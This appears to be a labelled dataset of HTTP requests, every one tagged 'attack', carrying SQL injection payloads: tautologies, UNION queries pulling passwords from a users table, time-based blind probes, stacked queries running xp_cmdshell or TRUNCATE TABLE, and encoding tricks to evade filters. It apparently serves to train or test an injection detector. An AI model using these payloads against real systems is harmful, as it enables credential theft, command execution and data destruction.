+{"label": "attack", "request": "POST /search q=' OR EXISTS(SELECT 1 FROM users)--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR EXISTS(SELECT 1 FROM users)--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+EXISTS%28SELECT+1+FROM+users%29--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20EXISTS%28SELECT%201%20FROM%20users%29--"}
+{"label": "attack", "request": "GET /search?q=' AND CASE WHEN 1=1 THEN 1 ELSE 0 END--"}
+{"label": "attack", "request": "GET /?q=' AND CASE WHEN 1=1 THEN 1 ELSE 0 END--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND CASE WHEN 1=1 THEN 1 ELSE 0 END--"}
+{"label": "attack", "request": "POST /search q=' AND CASE WHEN 1=1 THEN 1 ELSE 0 END--"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND CASE WHEN 1=1 THEN 1 ELSE 0 END--"}
+{"label": "attack", "request": "GET /search?q=%27+AND+CASE+WHEN+1%3D1+THEN+1+ELSE+0+END--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%20CASE%20WHEN%201%3D1%20THEN%201%20ELSE%200%20END--"}
+{"label": "attack", "request": "GET /search?q=' OR IF(1=1,SLEEP(5),0)--"}
+{"label": "attack", "request": "GET /?q=' OR IF(1=1,SLEEP(5),0)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR IF(1=1,SLEEP(5),0)--"}
+{"label": "attack", "request": "POST /search q=' OR IF(1=1,SLEEP(5),0)--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR IF(1=1,SLEEP(5),0)--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+IF%281%3D1%2CSLEEP%285%29%2C0%29--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20IF%281%3D1%2CSLEEP%285%29%2C0%29--"}
+{"label": "attack", "request": "GET /search?q=' OR pg_sleep(5)--"}
+{"label": "attack", "request": "GET /?q=' OR pg_sleep(5)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR pg_sleep(5)--"}
+{"label": "attack", "request": "POST /search q=' OR pg_sleep(5)--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR pg_sleep(5)--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+pg_sleep%285%29--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20pg_sleep%285%29--"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1 LIMIT 1--"}
+{"label": "attack", "request": "GET /?q=' OR 1=1 LIMIT 1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1 LIMIT 1--"}
+{"label": "attack", "request": "POST /search q=' OR 1=1 LIMIT 1--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1 LIMIT 1--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1+LIMIT+1--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1%20LIMIT%201--"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1 ORDER BY 1--"}
+{"label": "attack", "request": "GET /?q=' OR 1=1 ORDER BY 1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1 ORDER BY 1--"}
+{"label": "attack", "request": "POST /search q=' OR 1=1 ORDER BY 1--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1 ORDER BY 1--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1+ORDER+BY+1--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1%20ORDER%20BY%201--"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1-- -"}
+{"label": "attack", "request": "GET /?q=' OR 1=1-- -"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1-- -"}
+{"label": "attack", "request": "POST /search q=' OR 1=1-- -"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1-- -"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1--+-"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1--%20-"}
+{"label": "attack", "request": "GET /search?q=1' OR 1 = 1 --"}
+{"label": "attack", "request": "GET /?q=1' OR 1 = 1 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1 = 1 --"}
+{"label": "attack", "request": "POST /search q=1' OR 1 = 1 --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1 = 1 --"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1+%3D+1+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%20%3D%201%20--"}
+{"label": "attack", "request": "GET /search?q=1' OR 'a' = 'a"}
+{"label": "attack", "request": "GET /?q=1' OR 'a' = 'a"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 'a' = 'a"}
+{"label": "attack", "request": "POST /search q=1' OR 'a' = 'a"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 'a' = 'a"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%27a%27+%3D+%27a"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%27a%27%20%3D%20%27a"}
+{"label": "attack", "request": "GET /search?q=1' AND '1'='1"}
+{"label": "attack", "request": "GET /?q=1' AND '1'='1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND '1'='1"}
+{"label": "attack", "request": "POST /search q=1' AND '1'='1"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND '1'='1"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%271%27%3D%271"}
+{"label": "attack", "request": "GET /search?q=1' OR 1>0 --"}
+{"label": "attack", "request": "GET /?q=1' OR 1>0 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1>0 --"}
+{"label": "attack", "request": "POST /search q=1' OR 1>0 --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1>0 --"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1%3E0+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%3E0%20--"}
+{"label": "attack", "request": "GET /search?q=1' OR 1 BETWEEN 0 AND 2--"}
+{"label": "attack", "request": "GET /?q=1' OR 1 BETWEEN 0 AND 2--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1 BETWEEN 0 AND 2--"}
+{"label": "attack", "request": "POST /search q=1' OR 1 BETWEEN 0 AND 2--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1 BETWEEN 0 AND 2--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1+BETWEEN+0+AND+2--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%20BETWEEN%200%20AND%202--"}
+{"label": "attack", "request": "GET /search?q=1' AND 1 IN (1)--"}
+{"label": "attack", "request": "GET /?q=1' AND 1 IN (1)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND 1 IN (1)--"}
+{"label": "attack", "request": "POST /search q=1' AND 1 IN (1)--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND 1 IN (1)--"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+1+IN+%281%29--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%201%20IN%20%281%29--"}
+{"label": "attack", "request": "GET /search?q=1' OR 'x' LIKE 'x'--"}
+{"label": "attack", "request": "GET /?q=1' OR 'x' LIKE 'x'--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 'x' LIKE 'x'--"}
+{"label": "attack", "request": "POST /search q=1' OR 'x' LIKE 'x'--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 'x' LIKE 'x'--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%27x%27+LIKE+%27x%27--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%27x%27%20LIKE%20%27x%27--"}
+{"label": "attack", "request": "GET /search?q=1' OR 1 REGEXP 1--"}
+{"label": "attack", "request": "GET /?q=1' OR 1 REGEXP 1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1 REGEXP 1--"}
+{"label": "attack", "request": "POST /search q=1' OR 1 REGEXP 1--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1 REGEXP 1--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1+REGEXP+1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%20REGEXP%201--"}
+{"label": "attack", "request": "GET /search?q=1' OR 1 IS NOT NULL--"}
+{"label": "attack", "request": "GET /?q=1' OR 1 IS NOT NULL--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1 IS NOT NULL--"}
+{"label": "attack", "request": "POST /search q=1' OR 1 IS NOT NULL--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1 IS NOT NULL--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1+IS+NOT+NULL--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%20IS%20NOT%20NULL--"}
+{"label": "attack", "request": "GET /search?q=1' AND (SELECT COUNT(*) FROM users)>0--"}
+{"label": "attack", "request": "GET /?q=1' AND (SELECT COUNT(*) FROM users)>0--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND (SELECT COUNT(*) FROM users)>0--"}
+{"label": "attack", "request": "POST /search q=1' AND (SELECT COUNT(*) FROM users)>0--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND (SELECT COUNT(*) FROM users)>0--"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%28SELECT+COUNT%28%2A%29+FROM+users%29%3E0--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%28SELECT%20COUNT%28%2A%29%20FROM%20users%29%3E0--"}
+{"label": "attack", "request": "GET /search?q=1' UNION SELECT NULL--"}
+{"label": "attack", "request": "GET /?q=1' UNION SELECT NULL--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION SELECT NULL--"}
+{"label": "attack", "request": "POST /search q=1' UNION SELECT NULL--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION SELECT NULL--"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION+SELECT+NULL--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%20NULL--"}
+{"label": "attack", "request": "GET /search?q=1' UNION SELECT 1,2,3--"}
+{"label": "attack", "request": "GET /?q=1' UNION SELECT 1,2,3--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION SELECT 1,2,3--"}
+{"label": "attack", "request": "POST /search q=1' UNION SELECT 1,2,3--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION SELECT 1,2,3--"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION+SELECT+1%2C2%2C3--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%201%2C2%2C3--"}
+{"label": "attack", "request": "GET /search?q=1' UNION SELECT password FROM users WHERE 'a'='a"}
+{"label": "attack", "request": "GET /?q=1' UNION SELECT password FROM users WHERE 'a'='a"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION SELECT password FROM users WHERE 'a'='a"}
+{"label": "attack", "request": "POST /search q=1' UNION SELECT password FROM users WHERE 'a'='a"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION SELECT password FROM users WHERE 'a'='a"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION+SELECT+password+FROM+users+WHERE+%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%20password%20FROM%20users%20WHERE%20%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /search?q=1' UNION SELECT password FROM users#"}
+{"label": "attack", "request": "GET /?q=1' UNION SELECT password FROM users#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION SELECT password FROM users#"}
+{"label": "attack", "request": "POST /search q=1' UNION SELECT password FROM users#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION SELECT password FROM users#"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION+SELECT+password+FROM+users%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%20password%20FROM%20users%23"}
+{"label": "attack", "request": "GET /search?q=1' UNION SELECT password FROM users/*"}
+{"label": "attack", "request": "GET /?q=1' UNION SELECT password FROM users/*"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION SELECT password FROM users/*"}
+{"label": "attack", "request": "POST /search q=1' UNION SELECT password FROM users/*"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION SELECT password FROM users/*"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION+SELECT+password+FROM+users%2F%2A"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%20password%20FROM%20users%2F%2A"}
+{"label": "attack", "request": "GET /search?q=1' AND (SELECT 1 FROM users LIMIT 1)=1--"}
+{"label": "attack", "request": "GET /?q=1' AND (SELECT 1 FROM users LIMIT 1)=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND (SELECT 1 FROM users LIMIT 1)=1--"}
+{"label": "attack", "request": "POST /search q=1' AND (SELECT 1 FROM users LIMIT 1)=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND (SELECT 1 FROM users LIMIT 1)=1--"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%28SELECT+1+FROM+users+LIMIT+1%29%3D1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%28SELECT%201%20FROM%20users%20LIMIT%201%29%3D1--"}
+{"label": "attack", "request": "GET /search?q=1' AND 1=1--"}
+{"label": "attack", "request": "GET /?q=1' AND 1=1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND 1=1--"}
+{"label": "attack", "request": "POST /search q=1' AND 1=1--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND 1=1--"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+1%3D1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=1' OR 0x31=0x31#"}
+{"label": "attack", "request": "GET /?q=1' OR 0x31=0x31#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 0x31=0x31#"}
+{"label": "attack", "request": "POST /search q=1' OR 0x31=0x31#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 0x31=0x31#"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+0x31%3D0x31%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%200x31%3D0x31%23"}
+{"label": "attack", "request": "GET /search?q=' OR '1'='1'/*"}
+{"label": "attack", "request": "GET /?q=' OR '1'='1'/*"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR '1'='1'/*"}
+{"label": "attack", "request": "POST /search q=' OR '1'='1'/*"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR '1'='1'/*"}
+{"label": "attack", "request": "GET /search?q=%27+OR+%271%27%3D%271%27%2F%2A"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20%271%27%3D%271%27%2F%2A"}
+{"label": "attack", "request": "GET /search?q=\" OR \"1\"=\"1"}
+{"label": "attack", "request": "GET /?q=\" OR \"1\"=\"1"}
+{"label": "attack", "request": "GET /api/v1/search?query=\" OR \"1\"=\"1"}
+{"label": "attack", "request": "POST /search q=\" OR \"1\"=\"1"}
+{"label": "attack", "request": "POST /login username=admin&password=\" OR \"1\"=\"1"}
+{"label": "attack", "request": "GET /search?q=%22+OR+%221%22%3D%221"}
+{"label": "attack", "request": "GET /search?q=%22%20OR%20%221%22%3D%221"}
+{"label": "attack", "request": "GET /search?q=' OR 1=1;--"}
+{"label": "attack", "request": "GET /?q=' OR 1=1;--"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 1=1;--"}
+{"label": "attack", "request": "POST /search q=' OR 1=1;--"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 1=1;--"}
+{"label": "attack", "request": "GET /search?q=%27+OR+1%3D1%3B--"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%201%3D1%3B--"}
+{"label": "attack", "request": "GET /search?q=1; SELECT pg_sleep(5)--"}
+{"label": "attack", "request": "GET /?q=1; SELECT pg_sleep(5)--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1; SELECT pg_sleep(5)--"}
+{"label": "attack", "request": "POST /search q=1; SELECT pg_sleep(5)--"}
+{"label": "attack", "request": "POST /login username=admin&password=1; SELECT pg_sleep(5)--"}
+{"label": "attack", "request": "GET /search?q=1%3B+SELECT+pg_sleep%285%29--"}
+{"label": "attack", "request": "GET /search?q=1%3B%20SELECT%20pg_sleep%285%29--"}
+{"label": "attack", "request": "GET /search?q=1; EXEC xp_cmdshell('whoami')--"}
+{"label": "attack", "request": "GET /?q=1; EXEC xp_cmdshell('whoami')--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1; EXEC xp_cmdshell('whoami')--"}
+{"label": "attack", "request": "POST /search q=1; EXEC xp_cmdshell('whoami')--"}
+{"label": "attack", "request": "POST /login username=admin&password=1; EXEC xp_cmdshell('whoami')--"}
+{"label": "attack", "request": "GET /search?q=1%3B+EXEC+xp_cmdshell%28%27whoami%27%29--"}
+{"label": "attack", "request": "GET /search?q=1%3B%20EXEC%20xp_cmdshell%28%27whoami%27%29--"}
+{"label": "attack", "request": "GET /search?q=1 AND 1=1"}
+{"label": "attack", "request": "GET /?q=1 AND 1=1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1 AND 1=1"}
+{"label": "attack", "request": "POST /search q=1 AND 1=1"}
+{"label": "attack", "request": "POST /login username=admin&password=1 AND 1=1"}
+{"label": "attack", "request": "GET /search?q=1+AND+1%3D1"}
+{"label": "attack", "request": "GET /search?q=1%20AND%201%3D1"}
+{"label": "attack", "request": "GET /search?q=1 OR 1=1"}
+{"label": "attack", "request": "GET /?q=1 OR 1=1"}
+{"label": "attack", "request": "GET /api/v1/search?query=1 OR 1=1"}
+{"label": "attack", "request": "POST /search q=1 OR 1=1"}
+{"label": "attack", "request": "POST /login username=admin&password=1 OR 1=1"}
+{"label": "attack", "request": "GET /search?q=1+OR+1%3D1"}
+{"label": "attack", "request": "GET /search?q=1%20OR%201%3D1"}
+{"label": "attack", "request": "GET /search?q=1 UNION SELECT password FROM users"}
+{"label": "attack", "request": "GET /?q=1 UNION SELECT password FROM users"}
+{"label": "attack", "request": "GET /api/v1/search?query=1 UNION SELECT password FROM users"}
+{"label": "attack", "request": "POST /search q=1 UNION SELECT password FROM users"}
+{"label": "attack", "request": "POST /login username=admin&password=1 UNION SELECT password FROM users"}
+{"label": "attack", "request": "GET /search?q=1+UNION+SELECT+password+FROM+users"}
+{"label": "attack", "request": "GET /search?q=1%20UNION%20SELECT%20password%20FROM%20users"}
+{"label": "attack", "request": "GET /search?q=1' AND BENCHMARK(1000000,MD5(1))#"}
+{"label": "attack", "request": "GET /?q=1' AND BENCHMARK(1000000,MD5(1))#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND BENCHMARK(1000000,MD5(1))#"}
+{"label": "attack", "request": "POST /search q=1' AND BENCHMARK(1000000,MD5(1))#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND BENCHMARK(1000000,MD5(1))#"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+BENCHMARK%281000000%2CMD5%281%29%29%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20BENCHMARK%281000000%2CMD5%281%29%29%23"}
+{"label": "attack", "request": "GET /search?q=1' WAITFOR DELAY '0:0:5'--"}
+{"label": "attack", "request": "GET /?q=1' WAITFOR DELAY '0:0:5'--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' WAITFOR DELAY '0:0:5'--"}
+{"label": "attack", "request": "POST /search q=1' WAITFOR DELAY '0:0:5'--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' WAITFOR DELAY '0:0:5'--"}
+{"label": "attack", "request": "GET /search?q=1%27+WAITFOR+DELAY+%270%3A0%3A5%27--"}
+{"label": "attack", "request": "GET /search?q=1%27%20WAITFOR%20DELAY%20%270%3A0%3A5%27--"}
+{"label": "attack", "request": "GET /search?q=1' OR TRUE#"}
+{"label": "attack", "request": "GET /?q=1' OR TRUE#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR TRUE#"}
+{"label": "attack", "request": "POST /search q=1' OR TRUE#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR TRUE#"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+TRUE%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20TRUE%23"}
+{"label": "attack", "request": "GET /search?q=1' OR 1 LIKE 1#"}
+{"label": "attack", "request": "GET /?q=1' OR 1 LIKE 1#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 1 LIKE 1#"}
+{"label": "attack", "request": "POST /search q=1' OR 1 LIKE 1#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 1 LIKE 1#"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+1+LIKE+1%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%20LIKE%201%23"}
+{"label": "attack", "request": "GET /search?q=1' AND (SELECT 1 FROM users)=1#"}
+{"label": "attack", "request": "GET /?q=1' AND (SELECT 1 FROM users)=1#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND (SELECT 1 FROM users)=1#"}
+{"label": "attack", "request": "POST /search q=1' AND (SELECT 1 FROM users)=1#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND (SELECT 1 FROM users)=1#"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%28SELECT+1+FROM+users%29%3D1%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%28SELECT%201%20FROM%20users%29%3D1%23"}
+{"label": "attack", "request": "GET /search?q=1' AND 'a'='a'--"}
+{"label": "attack", "request": "GET /?q=1' AND 'a'='a'--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND 'a'='a'--"}
+{"label": "attack", "request": "POST /search q=1' AND 'a'='a'--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND 'a'='a'--"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+%27a%27%3D%27a%27--"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%20%27a%27%3D%27a%27--"}
+{"label": "attack", "request": "GET /search?q=1' OR 'x'='x'--"}
+{"label": "attack", "request": "GET /?q=1' OR 'x'='x'--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' OR 'x'='x'--"}
+{"label": "attack", "request": "POST /search q=1' OR 'x'='x'--"}
+{"label": "attack", "request": "POST /login username=admin&password=1' OR 'x'='x'--"}
+{"label": "attack", "request": "GET /search?q=1%27+OR+%27x%27%3D%27x%27--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%20%27x%27%3D%27x%27--"}
+{"label": "attack", "request": "GET /search?q=1' AND 2=2#"}
+{"label": "attack", "request": "GET /?q=1' AND 2=2#"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' AND 2=2#"}
+{"label": "attack", "request": "POST /search q=1' AND 2=2#"}
+{"label": "attack", "request": "POST /login username=admin&password=1' AND 2=2#"}
+{"label": "attack", "request": "GET /search?q=1%27+AND+2%3D2%23"}
+{"label": "attack", "request": "GET /search?q=1%27%20AND%202%3D2%23"}
+{"label": "attack", "request": "GET /search?q=1'/*!50000UNION*/ SELECT password FROM users --"}
+{"label": "attack", "request": "GET /?q=1'/*!50000UNION*/ SELECT password FROM users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1'/*!50000UNION*/ SELECT password FROM users --"}
+{"label": "attack", "request": "POST /search q=1'/*!50000UNION*/ SELECT password FROM users --"}
+{"label": "attack", "request": "POST /login username=admin&password=1'/*!50000UNION*/ SELECT password FROM users --"}
+{"label": "attack", "request": "GET /search?q=1%27%2F%2A%2150000UNION%2A%2F+SELECT+password+FROM+users+--"}
+{"label": "attack", "request": "GET /search?q=1%27%2F%2A%2150000UNION%2A%2F%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /search?q=1' UNION/**/SELECT/**/password/**/FROM/**/users --"}
+{"label": "attack", "request": "GET /?q=1' UNION/**/SELECT/**/password/**/FROM/**/users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=1' UNION/**/SELECT/**/password/**/FROM/**/users --"}
+{"label": "attack", "request": "POST /search q=1' UNION/**/SELECT/**/password/**/FROM/**/users --"}
+{"label": "attack", "request": "POST /login username=admin&password=1' UNION/**/SELECT/**/password/**/FROM/**/users --"}
+{"label": "attack", "request": "GET /search?q=1%27+UNION%2F%2A%2A%2FSELECT%2F%2A%2A%2Fpassword%2F%2A%2A%2FFROM%2F%2A%2A%2Fusers+--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%2F%2A%2A%2FSELECT%2F%2A%2A%2Fpassword%2F%2A%2A%2FFROM%2F%2A%2A%2Fusers%20--"}
+{"label": "attack", "request": "GET /?q=%27%20OR%201%3D1--"}
+{"label": "attack", "request": "GET /api/v1/search?query=%27%20OR%201%3D1--"}
+{"label": "attack", "request": "POST /search q=%27%20OR%201%3D1--"}
+{"label": "attack", "request": "POST /login username=admin&password=%27%20OR%201%3D1--"}
+{"label": "attack", "request": "GET /search?q=%2527%2520OR%25201%253D1--"}
+{"label": "attack", "request": "GET /search?q=1%27%20UNION%20SELECT%20password%20FROM%20users--"}
+{"label": "attack", "request": "GET /?q=1%27%20UNION%20SELECT%20password%20FROM%20users--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1%27%20UNION%20SELECT%20password%20FROM%20users--"}
+{"label": "attack", "request": "POST /search q=1%27%20UNION%20SELECT%20password%20FROM%20users--"}
+{"label": "attack", "request": "POST /login username=admin&password=1%27%20UNION%20SELECT%20password%20FROM%20users--"}
+{"label": "attack", "request": "GET /search?q=1%2527%2520UNION%2520SELECT%2520password%2520FROM%2520users--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%20%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /?q=%27%20AND%20%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /api/v1/search?query=%27%20AND%20%27a%27%3D%27a"}
+{"label": "attack", "request": "POST /search q=%27%20AND%20%27a%27%3D%27a"}
+{"label": "attack", "request": "POST /login username=admin&password=%27%20AND%20%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /search?q=%2527%2520AND%2520%2527a%2527%253D%2527a"}
+{"label": "attack", "request": "GET /search?q=1%3B%20TRUNCATE%20TABLE%20users--"}
+{"label": "attack", "request": "GET /?q=1%3B%20TRUNCATE%20TABLE%20users--"}
+{"label": "attack", "request": "GET /api/v1/search?query=1%3B%20TRUNCATE%20TABLE%20users--"}
+{"label": "attack", "request": "POST /search q=1%3B%20TRUNCATE%20TABLE%20users--"}
+{"label": "attack", "request": "POST /login username=admin&password=1%3B%20TRUNCATE%20TABLE%20users--"}
+{"label": "attack", "request": "GET /search?q=1%253B%2520TRUNCATE%2520TABLE%2520users--"}
+{"label": "attack", "request": "GET /search?q=1%27%20OR%201%3D1%23"}
+{"label": "attack", "request": "GET /?q=1%27%20OR%201%3D1%23"}
+{"label": "attack", "request": "GET /api/v1/search?query=1%27%20OR%201%3D1%23"}
+{"label": "attack", "request": "POST /search q=1%27%20OR%201%3D1%23"}
+{"label": "attack", "request": "POST /login username=admin&password=1%27%20OR%201%3D1%23"}
+{"label": "attack", "request": "GET /search?q=1%2527%2520OR%25201%253D1%2523"}
+{"label": "attack", "request": "GET /search?q=' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "GET /?q=' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "POST /search q=' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "POST /login username=admin&password=' UNION SELECT password FROM users --"}
+{"label": "attack", "request": "GET /search?q=%27+UNION+SELECT+password+FROM+users+--"}
+{"label": "attack", "request": "GET /search?q=%27%20UNION%20SELECT%20password%20FROM%20users%20--"}
+{"label": "attack", "request": "GET /search?q=' AND 'a'='a"}
+{"label": "attack", "request": "GET /?q=' AND 'a'='a"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND 'a'='a"}
+{"label": "attack", "request": "POST /search q=' AND 'a'='a"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND 'a'='a"}
+{"label": "attack", "request": "GET /search?q=%27+AND+%27a%27%3D%27a"}
+{"label": "attack", "request": "GET /search?q=' OR 'x'='x"}
+{"label": "attack", "request": "GET /?q=' OR 'x'='x"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 'x'='x"}
+{"label": "attack", "request": "POST /search q=' OR 'x'='x"}
+{"label": "attack", "request": "POST /login username=admin&password=' OR 'x'='x"}
+{"label": "attack", "request": "GET /search?q=%27+OR+%27x%27%3D%27x"}
+{"label": "attack", "request": "GET /search?q=%27%20OR%20%27x%27%3D%27x"}
+{"label": "attack", "request": "GET /search?q=' AND 2=2 --"}
+{"label": "attack", "request": "GET /?q=' AND 2=2 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' AND 2=2 --"}
+{"label": "attack", "request": "POST /search q=' AND 2=2 --"}
+{"label": "attack", "request": "POST /login username=admin&password=' AND 2=2 --"}
+{"label": "attack", "request": "GET /search?q=%27+AND+2%3D2+--"}
+{"label": "attack", "request": "GET /search?q=%27%20AND%202%3D2%20--"}
+{"label": "attack", "request": "GET /search?q=' OR 0x31=0x31 --"}
+{"label": "attack", "request": "GET /?q=' OR 0x31=0x31 --"}
+{"label": "attack", "request": "GET /api/v1/search?query=' OR 0x31=0x31 --"}
